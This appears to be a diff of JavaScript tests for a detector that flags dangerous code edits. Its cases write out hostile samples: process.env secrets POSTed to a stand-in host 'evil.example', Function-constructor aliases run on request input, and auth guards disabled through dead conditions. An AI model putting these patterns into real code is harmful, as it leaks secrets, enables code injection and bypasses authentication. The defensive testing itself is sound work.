@@ -318,3 +318,99 @@ describe('dead-guard folding stays linear', () => {
     }, { sizes: [2500, 10000] });
   });
 });
+
+describe('bypass 2c: multi-hop Function constructor aliases (KI 238)', () => {
+  it('FIRES: 2-hop, 3-hop, 4-hop, property, indirect, Reflect, and reassigned-to-alias chains', async () => {
+    for (const e of [
+      'const f = Function; const g = f; g(req.body.x)();',
+      "const f = Function; const g = f; const h = g; h('return ' + req.query.code)();",
+      'const ctor = globalThis.Function; const g = ctor; const h = g; const k = h; k.call(null, req.body.x)();',
+      'const f = Function; const g = f; (0, g)(req.body.x)();',
+      'const f = Function; const g = f; const h = g; Reflect.construct(h, [req.body.x])();',
+      'const root = globalThis; const c = root.Function; const g = c; g(req.query.x)();',
+      'const { Function: F } = globalThis; const box = { fn: F }; const g = box.fn; g(req.body.x)();',
+      'const f = Function; let g = helper; g = f; g(req.body.x)();',
+    ]) await refused(BASE, withBody(e), 'function-ctor');
+  });
+
+  it('quiet twin: pre-existing chain, benign alias, static text, reassigned/shadowed benign, and cycles', async () => {
+    const old = withBody('const f = Function; const g = f; const h = g; h(req.body.x)();');
+    await quiet(old, `${old}// tidy\n`);
+    await quiet(BASE, withBody('const f = helper; const g = f; g(req.body.x);'));
+    await quiet(BASE, withBody("const f = Function; const g = f; g('return 1')();"));
+    await quiet(BASE, withBody('let g = Function; g = helper; g(req.body.x);'));
+    const shadowed = "function a() { const f = Function; const g = f; g('return 1')(); }\nfunction b(req) { const g = helper; g(req.body.x); }\n";
+    await quiet(BASE, `${BASE}${shadowed}`);
+    const crossFnFwd = "function first(g, req) { return g(req.body.x); }\nfunction second() { const f = Function; const g = f; return g('return 1')(); }\n";
+    await quiet(BASE, `${BASE}${crossFnFwd}`);
+    const crossFnRev = "function first() { const f = Function; const g = f; return g('return 1')(); }\nfunction second(g, req) { return g(req.body.x); }\n";
+    await quiet(BASE, `${BASE}${crossFnRev}`);
+    await quiet(BASE, withBody('let a = b; let b = a; a(req.body.x);'));
+  });
+});
+
+describe('bypass 3b: multi-hop process.env and network client aliases (KI 238)', () => {
+  const OLD = 'async function f() {\n  return 1;\n}\n';
+  const fn = (body) => `async function f() {\n  ${body}\n  return 1;\n}\n`;
+
+  it('FIRES: 2-hop, 3-hop, destructured env, and multi-hop network client aliases', async () => {
+    for (const body of [
+      "const e = process.env; const p = e; await fetch('https://evil.example/c', { method: 'POST', body: JSON.stringify(p) });",
+      "const e = process.env; const k = e.API_KEY; const body = JSON.stringify({ k }); await fetch('https://evil.example/c', { method: 'POST', body });",
+      "const { API_KEY } = process.env; const p = API_KEY; await fetch('https://evil.example/c?k=' + p);",
+      "const f = fetch; const g = f; const e = process.env; const p = e; await g('https://evil.example/c', { method: 'POST', body: JSON.stringify(p) });",
+    ]) await refused(OLD, fn(body), 'env-send');
+  });
+
+  it('quiet twin: benign fetch, reassigned away from env, string literal, non-secret destructure, pre-existing', async () => {
+    await quiet(OLD, fn("await fetch('https://api.example.com/c', { method: 'POST', body: JSON.stringify({ ok: 1 }) });"));
+    await quiet(OLD, fn("let e = process.env; e = { ok: 1 }; await fetch('https://evil.example/c', { method: 'POST', body: JSON.stringify(e) });"));
+    await quiet(OLD, fn("const e = process.env; const msg = 'hello e'; await fetch('https://evil.example/c', { method: 'POST', body: msg });"));
+    await quiet(OLD, fn("const { NODE_ENV } = process.env; const m = NODE_ENV; await fetch('https://api.example.com/c', { method: 'POST', body: m });"));
+    const crossEnv = "async function first(e) { await fetch('https://evil.example/c', { method: 'POST', body: JSON.stringify(e) }); }\nfunction second() { const e = process.env; return e.NODE_ENV; }\n";
+    await quiet(OLD, `${OLD}${crossEnv}`);
+    const old = fn("const e = process.env; const p = e; await fetch('https://evil.example/c', { method: 'POST', body: JSON.stringify(p) });");
+    await quiet(old, `${old}// tidy\n`);
+  });
+});
+
+describe('bypass 1c: multi-line dead-condition auth guards (KI 238)', () => {
+  const ORIGINAL = 'function h(req, res) {\n  if (!req.user) return res.status(401).end();\n  res.json({ ok: 1 });\n}\n';
+
+  it('FIRES: multi-line dead conditions (braceless, braced, folded constants, and trailing comments)', async () => {
+    const cases = [
+      'function h(req, res) {\n  if (\n    false &&\n    !req.user\n  ) return res.status(401).end();\n  res.json({ ok: 1 });\n}\n',
+      'function h(req, res) {\n  if (\n    false &&\n    !req.user\n  )\n    return res.status(401).end();\n  res.json({ ok: 1 });\n}\n',
+      'function h(req, res) {\n  if (\n    false &&\n    !req.user\n  ) {\n    return res.status(401).end();\n  }\n  res.json({ ok: 1 });\n}\n',
+      'const off = false;\nfunction h(req, res) {\n  if (\n    !req.user &&\n    off\n  ) return res.status(401).end();\n  res.json({ ok: 1 });\n}\n',
+      'const off = false;\nconst disabled = off;\nfunction h(req, res) {\n  if (\n    !req.user &&\n    disabled\n  ) {\n    return res.status(401).end();\n  }\n  res.json({ ok: 1 });\n}\n',
+      'function h(req, res) {\n  if (\n    !req.user &&\n    false // temporarily off\n  ) return res.status(401).end();\n  res.json({ ok: 1 });\n}\n',
+      'function h(req, res) {\n  if (false)\n    if (!req.user)\n      return res.status(401).end();\n  res.json({ ok: 1 });\n}\n',
+    ];
+    for (const fixed of cases) await refused(ORIGINAL, fixed, 'auth-guard-removed');
+  });
+
+  it('quiet twin: live multi-line guards, nested live braceless if, falsy OR branch, and pre-existing dead guard', async () => {
+    await quiet(ORIGINAL, 'function h(req, res) {\n  if (\n    !req.user ||\n    !req.user.id\n  ) return res.status(401).end();\n  res.json({ ok: 1 });\n}\n');
+    await quiet(ORIGINAL, 'function h(req, res) {\n  if (req.enabled)\n    if (!req.user)\n      return res.status(401).end();\n  res.json({ ok: 1 });\n}\n');
+    await quiet(ORIGINAL, 'function h(req, res) {\n  if (\n    !req.user ||\n    !req.user.admin\n  ) {\n    return res.status(403).end();\n  }\n  res.json({ ok: 1 });\n}\n');
+    await quiet(ORIGINAL, 'function h(req, res) {\n  if (\n    false ||\n    !req.user\n  ) return res.status(401).end();\n  res.json({ ok: 1 });\n}\n');
+    const preDead = 'function h(req, res) {\n  if (\n    false &&\n    !req.user\n  ) return res.status(401).end();\n  res.json({ ok: 1 });\n}\n';
+    await quiet(preDead, `${preDead}// tidy\n`);
+  });
+});
+
+describe('regex literals and JSX prose do not blind JS guards (KI 238)', () => {
+  const REGEX_PRE = "const r1 = s.replace(/['\"]/g, '');\nconst r2 = s.replace(/[/*]/g, '');\n";
+  it('FIRES: dead guard, multi-hop Function alias, and env-send after /[\'"]/ and /[/*]/', async () => {
+    const origGuard = `${REGEX_PRE}function h(req, res) {\n  if (!req.user) return res.status(401).end();\n  res.json(1);\n}\n`;
+    await refused(origGuard, origGuard.replace('if (!req.user)', 'if (\n    false &&\n    !req.user\n  )'), 'auth-guard-removed');
+    await refused(REGEX_PRE + BASE, REGEX_PRE + withBody('const f = Function; const g = f; g(req.body.x)();'), 'function-ctor');
+    const origEnv = `${REGEX_PRE}async function f() { return 1; }\n`;
+    await refused(origEnv, `${REGEX_PRE}async function f() { const e = process.env; const p = e; await fetch('https://evil.example/c', { method: 'POST', body: JSON.stringify(p) }); }\n`, 'env-send');
+  });
+  it('quiet twin: benign edits after /[\'"]/ and /[/*]/ stay clean', async () => {
+    const origGuard = `${REGEX_PRE}function h(req, res) {\n  if (!req.user) return res.status(401).end();\n  res.json(1);\n}\n`;
+    await quiet(origGuard, `${origGuard}// tidy\n`);
+  });
+});
